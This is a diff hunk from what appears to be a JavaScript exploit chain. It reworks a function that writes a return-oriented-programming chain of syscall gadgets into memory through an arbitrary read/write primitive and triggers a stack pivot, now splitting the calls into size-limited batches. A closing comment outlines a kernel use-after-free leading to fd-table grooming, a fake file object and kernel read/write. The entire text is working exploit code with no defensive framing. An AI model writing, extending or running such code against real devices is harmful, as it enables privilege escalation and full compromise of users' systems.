@@ -588,24 +588,36 @@ function run(){
                     return trig(22);
                   };
                   var doMultiSys=function(calls){
-                    RW.setWindow(0x200000000n);
-                    var HBV=new DataView(srcView.buffer);
-                    var sa=baseAddr+0x7000n, so=Number(sa-0x200000000n), qO=so;
-                    var W=function(v){HBV.setBigUint64(qO,BigInt(v),true);qO+=8;};
+                    var MAX_ENTRIES=480;
+                    var TAIL_SZ=4+tailC.length;
                     var ag=[GD_POP_RDI,GD_POP_RSI,GD_POP_RDX,GD_POP_RCX,GD_POP_R8,GD_POP_R9];
-                    for(var ci=0;ci<calls.length;ci++){
-                      var c=calls[ci];
-                      var stub=(c.num===999)?(mp-0x5a70n):(mp+BigInt(SYSOFF[c.num]));
-                      for(var ai=0;ai<c.args.length&&ai<6;ai++){W(ag[ai]);W(c.args[ai]);}
-                      W(GD_POP_RAX);W(stub);W(GD_JMP_RAX);
-                      if(c.save){W(GD_POP_RDX);W(c.save);W(GD_MOV_RDX_RAX);}
+                    var bS=0;
+                    while(bS<calls.length){
+                      RW.setWindow(0x200000000n);
+                      var HBV=new DataView(srcView.buffer);
+                      var sa=baseAddr+0x7000n, so=Number(sa-0x200000000n), qO=so;
+                      var W=function(v){HBV.setBigUint64(qO,BigInt(v),true);qO+=8;};
+                      var eC=0, bE=bS;
+                      for(var ci=bS;ci<calls.length;ci++){
+                        var nE=Math.min(calls[ci].args.length,6)*2+3+(calls[ci].save?3:0);
+                        if(eC+nE+TAIL_SZ>MAX_ENTRIES && ci>bS) break;
+                        eC+=nE; bE=ci+1;
+                      }
+                      for(var ci=bS;ci<bE;ci++){
+                        var c=calls[ci];
+                        var stub=(c.num===999)?(mp-0x5a70n):(mp+BigInt(SYSOFF[c.num]));
+                        for(var ai=0;ai<c.args.length&&ai<6;ai++){W(ag[ai]);W(c.args[ai]);}
+                        W(GD_POP_RAX);W(stub);W(GD_JMP_RAX);
+                        if(c.save){W(GD_POP_RDX);W(c.save);W(GD_MOV_RDX_RAX);}
+                      }
+                      W(GD_POP_RDX);W(SCR);W(GD_MOV_RDX_RAX);W(GD_POP_RCX);
+                      for(var ti=0;ti<tailC.length;ti++) W(tailC[ti]);
+                      dv.setBigUint64(0x280,GD_POP_RDI,true);
+                      dv.setBigUint64(0x288,sa,true);
+                      dv.setBigUint64(0x290,GD_MRSP_RDI,true);
+                      trig(22);
+                      bS=bE;
                     }
-                    W(GD_POP_RDX);W(SCR);W(GD_MOV_RDX_RAX);W(GD_POP_RCX);
-                    for(var ti=0;ti<tailC.length;ti++) W(tailC[ti]);
-                    dv.setBigUint64(0x280,GD_POP_RDI,true);
-                    dv.setBigUint64(0x288,sa,true);
-                    dv.setBigUint64(0x290,GD_MRSP_RDI,true);
-                    trig(22);
                   };
                   // x633: DCE ctx UAF -> dup2(fd,191) fdgrowtable(192)=0x6d0 bucket7 -> fd_ofiles fake file -> kernel R/W
                   var P=0x4000n,F=0x4200n;
